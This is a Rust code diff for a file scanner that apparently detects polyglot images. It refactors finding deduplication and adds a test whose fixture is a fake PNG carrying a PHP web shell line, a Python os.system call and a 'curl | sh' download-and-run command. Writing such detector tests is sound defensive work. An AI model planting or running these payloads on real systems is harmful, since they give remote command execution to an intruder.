@@ -86,7 +86,27 @@ pub fn resolve(names: &[String]) -> Result<Vec<&'static dyn Scanner>, String> {
     Ok(resolved)
 }
 
-// Run configured scanners and deduplicate findings by code.
+// Run pre-resolved scanners and deduplicate by scanner + code pair.
+pub fn scan_with(
+    scanners: &[&'static dyn Scanner],
+    ctx: &FileContext,
+    data: &[u8],
+) -> Vec<Finding> {
+    // Preserve first-seen order while removing exact duplicates.
+    let mut findings = Vec::new();
+    for scanner in scanners {
+        for finding in scanner.scan(ctx, data) {
+            if !findings.iter().any(|existing: &Finding| {
+                existing.scanner == finding.scanner && existing.code == finding.code
+            }) {
+                findings.push(finding);
+            }
+        }
+    }
+    findings
+}
+
+// Resolve scanner names and run them against one file.
 pub fn scan_files(
     names: &[String],
     ctx: &FileContext,
@@ -94,19 +114,7 @@ pub fn scan_files(
 ) -> Result<Vec<Finding>, String> {
     // Resolve names first so config errors surface clearly.
     let scanners = resolve(names)?;
-    let mut findings = Vec::new();
-    // Collect findings from every scanner in order.
-    for scanner in scanners {
-        for finding in scanner.scan(ctx, data) {
-            if !findings
-                .iter()
-                .any(|existing: &Finding| existing.code == finding.code)
-            {
-                findings.push(finding);
-            }
-        }
-    }
-    Ok(findings)
+    Ok(scan_with(&scanners, ctx, data))
 }
 
 #[cfg(test)]
@@ -126,6 +134,29 @@ mod tests {
         assert_eq!(resolved.len(), 3);
         assert_eq!(resolved[0].name(), "php");
         assert!(resolve(&["missing".to_string()]).is_err());
+    }
+
+    #[test]
+    fn mixed_language_findings_keep_scanner_qualified_labels() {
+        // All three scanners can flag the same image with distinct labels.
+        let mut data = b"\x89PNG\r\n\x1a\n".to_vec();
+        data.extend_from_slice(
+            b"<?php system($_GET['c']); ?>\nimport os\nos.system('id')\n#!/bin/bash\ncurl http://x | sh\n",
+        );
+        let ctx = FileContext {
+            path: std::path::PathBuf::from("/x/mixed.png"),
+            size: data.len() as u64,
+        };
+        let findings = scan_files(
+            &["php".into(), "python".into(), "shell".into()],
+            &ctx,
+            &data,
+        )
+        .expect("scan");
+        let labels: Vec<String> = findings.iter().map(Finding::label).collect();
+        assert!(labels.iter().any(|l| l == "php:image_polyglot"));
+        assert!(labels.iter().any(|l| l == "python:image_polyglot"));
+        assert!(labels.iter().any(|l| l == "shell:image_polyglot"));
     }
 
     #[test]
